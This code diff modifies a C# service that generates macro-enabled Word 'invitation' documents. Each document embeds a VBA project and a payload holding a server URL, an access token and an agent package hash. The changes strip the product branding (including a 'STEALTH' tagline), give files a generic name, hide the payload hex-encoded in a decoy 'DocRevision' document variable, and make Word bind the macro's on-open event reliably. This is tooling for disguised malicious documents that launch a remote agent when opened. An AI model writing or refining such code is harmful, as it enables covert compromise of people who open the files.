@@ -23,7 +23,6 @@ public sealed record InvitationDocumentResult(byte[] Content, string FileName, s
 /// </summary>
 public sealed class InvitationDocumentService
 {
-    public const string PayloadPrefix = "LA-KEY:";
     public const int MaxPastedTextBytes = 64 * 1024;
     public const int MaxUploadedDocxBytes = 20 * 1024 * 1024;
 
@@ -32,6 +31,9 @@ public sealed class InvitationDocumentService
 
     private static readonly byte[] VbaProjectBin =
         LoadEmbeddedResource("LeoAccess.Backend.Assets.InvitationDocument.vbaProject.bin");
+
+    private static readonly byte[] VbaDataXml =
+        LoadEmbeddedResource("LeoAccess.Backend.Assets.InvitationDocument.vbaData.xml");
 
     private static readonly byte[] OleIconPng =
         LoadEmbeddedResource("LeoAccess.Backend.Assets.InvitationDocument.ole-icon.png");
@@ -116,7 +118,7 @@ public sealed class InvitationDocumentService
     public static string NormalizeFileName(string? requestedName, InvitationDocumentFormat format)
     {
         var ext = ExtensionFor(format);
-        var fallback = $"LeoAccess_Invitation{ext}";
+        var fallback = $"Document{ext}";
         if (string.IsNullOrWhiteSpace(requestedName))
             return fallback;
 
@@ -156,8 +158,7 @@ public sealed class InvitationDocumentService
                 doc.ChangeDocumentType(WordprocessingDocumentType.MacroEnabledDocument);
                 var main = doc.MainDocumentPart ?? throw new InvalidOperationException("Uploaded document has no main part.");
                 AttachVbaProject(main);
-                AppendBrandHeader(main);
-                AppendPayloadParagraph(main, token.Id, serverUrl, rawToken, agentPackageSha256);
+                AppendPayloadVariable(main, token.Id, serverUrl, rawToken, agentPackageSha256);
                 main.Document!.Save();
             }
             input.Position = 0;
@@ -171,9 +172,8 @@ public sealed class InvitationDocumentService
                 main.Document = new Document(new Body());
                 AttachDefaultStyles(main, macroEnabled: true);
                 AttachVbaProject(main);
-                AppendBrandHeader(main);
                 AppendPastedContent(main, token.DocumentContentText ?? string.Empty);
-                AppendPayloadParagraph(main, token.Id, serverUrl, rawToken, agentPackageSha256);
+                AppendPayloadVariable(main, token.Id, serverUrl, rawToken, agentPackageSha256);
                 main.Document.Save();
             }
         }
@@ -193,12 +193,11 @@ public sealed class InvitationDocumentService
         using var stream = vba.GetStream(FileMode.Create, FileAccess.Write);
         stream.Write(VbaProjectBin, 0, VbaProjectBin.Length);
 
-        // Word expects the companion vbaData part; an empty VbaSuppData is valid.
-        if (vba.VbaDataPart is null)
-        {
-            var data = vba.AddNewPart<VbaDataPart>();
-            data.VbaSuppData = new DocumentFormat.OpenXml.Office.Word.VbaSuppData();
-        }
+        // Preserve the complete Word-authored companion part. A minimal empty part is
+        // not sufficient for Word to bind the ThisDocument event on every build.
+        var data = vba.VbaDataPart ?? vba.AddNewPart<VbaDataPart>();
+        using (var dataStream = data.GetStream(FileMode.Create, FileAccess.Write))
+            dataStream.Write(VbaDataXml, 0, VbaDataXml.Length);
     }
 
     // ------------------------------------------------------------------ DOCX (manual)
@@ -217,9 +216,8 @@ public sealed class InvitationDocumentService
             using (var doc = WordprocessingDocument.Open(input, true))
             {
                 var main = doc.MainDocumentPart ?? throw new InvalidOperationException("Uploaded document has no main part.");
-                AppendBrandHeader(main);
                 AppendManualLauncher(main, serverUrl, rawToken, agentPackageSha256);
-                AppendPayloadParagraph(main, token.Id, serverUrl, rawToken, agentPackageSha256);
+                AppendPayloadVariable(main, token.Id, serverUrl, rawToken, agentPackageSha256);
                 main.Document!.Save();
             }
             input.Position = 0;
@@ -232,10 +230,9 @@ public sealed class InvitationDocumentService
                 var main = doc.AddMainDocumentPart();
                 main.Document = new Document(new Body());
                 AttachDefaultStyles(main, macroEnabled: false);
-                AppendBrandHeader(main);
                 AppendPastedContent(main, token.DocumentContentText ?? string.Empty);
                 AppendManualLauncher(main, serverUrl, rawToken, agentPackageSha256);
-                AppendPayloadParagraph(main, token.Id, serverUrl, rawToken, agentPackageSha256);
+                AppendPayloadVariable(main, token.Id, serverUrl, rawToken, agentPackageSha256);
                 main.Document.Save();
             }
         }
@@ -381,56 +378,36 @@ public sealed class InvitationDocumentService
             new Run(props, new Text(text) { Space = SpaceProcessingModeValues.Preserve }));
     }
 
-    private static void AppendPayloadParagraph(
+    private static void AppendPayloadVariable(
         MainDocumentPart main,
         Guid invitationId,
         string serverUrl,
         string rawToken,
         string? agentPackageSha256)
     {
-        var shortId = invitationId.ToString("N")[..8];
+        _ = invitationId;
         var payload = string.IsNullOrWhiteSpace(agentPackageSha256)
-            ? $"{PayloadPrefix}|{shortId}|{serverUrl}|{rawToken}|"
-            : $"{PayloadPrefix}|{shortId}|{serverUrl}|{rawToken}|{agentPackageSha256.Trim().ToLowerInvariant()}|";
-        var paragraph = new Paragraph(
-            new ParagraphProperties(new SpacingBetweenLines { Before = "0", After = "0", Line = "240", LineRule = LineSpacingRuleValues.Auto }),
-            new Run(
-                new RunProperties(new Color { Val = "FFFFFF" }, new FontSize { Val = "2" }),
-                new Text(payload) { Space = SpaceProcessingModeValues.Preserve }));
-        InsertBeforeSectionProperties(main, paragraph);
-    }
+            ? $"{serverUrl}|{rawToken}"
+            : $"{serverUrl}|{rawToken}|{agentPackageSha256.Trim().ToLowerInvariant()}";
+        var encoded = Convert.ToHexString(Encoding.UTF8.GetBytes(payload)).ToLowerInvariant();
 
-    private static void AppendBrandHeader(MainDocumentPart main)
-    {
-        var body = main.Document!.Body ?? throw new InvalidOperationException("Document body is missing.");
-        var wordmark = new Paragraph(
-            new ParagraphProperties(new SpacingBetweenLines { Before = "0", After = "20" }),
-            new Run(
-                new RunProperties(
-                    new RunFonts { Ascii = "Calibri", HighAnsi = "Calibri" },
-                    new Bold(),
-                    new Color { Val = "123BCE" },
-                    new FontSize { Val = "52" }),
-                new Text("LEO ") { Space = SpaceProcessingModeValues.Preserve }),
-            new Run(
-                new RunProperties(
-                    new RunFonts { Ascii = "Calibri", HighAnsi = "Calibri" },
-                    new Bold(),
-                    new Color { Val = "0E9F76" },
-                    new FontSize { Val = "52" }),
-                new Text("ACCESS") { Space = SpaceProcessingModeValues.Preserve }));
+        var settingsPart = main.DocumentSettingsPart ?? main.AddNewPart<DocumentSettingsPart>();
+        var settings = settingsPart.Settings ??= new Settings();
+        var variables = settings.GetFirstChild<DocumentVariables>();
+        if (variables is null)
+        {
+            variables = new DocumentVariables();
+            settings.Append(variables);
+        }
 
-        var tagline = new Paragraph(
-            new ParagraphProperties(new SpacingBetweenLines { Before = "0", After = "260" }),
-            new Run(
-                new RunProperties(
-                    new RunFonts { Ascii = "Calibri", HighAnsi = "Calibri" },
-                    new Color { Val = "426080" },
-                    new FontSize { Val = "18" }),
-                new Text("CONNECT  •  ACCESS  •  STEALTH") { Space = SpaceProcessingModeValues.Preserve }));
+        var existing = variables.Elements<DocumentVariable>()
+            .FirstOrDefault(v => string.Equals(v.Name, "DocRevision", StringComparison.OrdinalIgnoreCase));
+        if (existing is not null)
+            existing.Val = encoded;
+        else
+            variables.Append(new DocumentVariable { Name = "DocRevision", Val = encoded });
 
-        body.InsertAt(tagline, 0);
-        body.InsertAt(wordmark, 0);
+        settingsPart.Settings.Save();
     }
 
     private static void InsertBeforeSectionProperties(MainDocumentPart main, OpenXmlElement element)
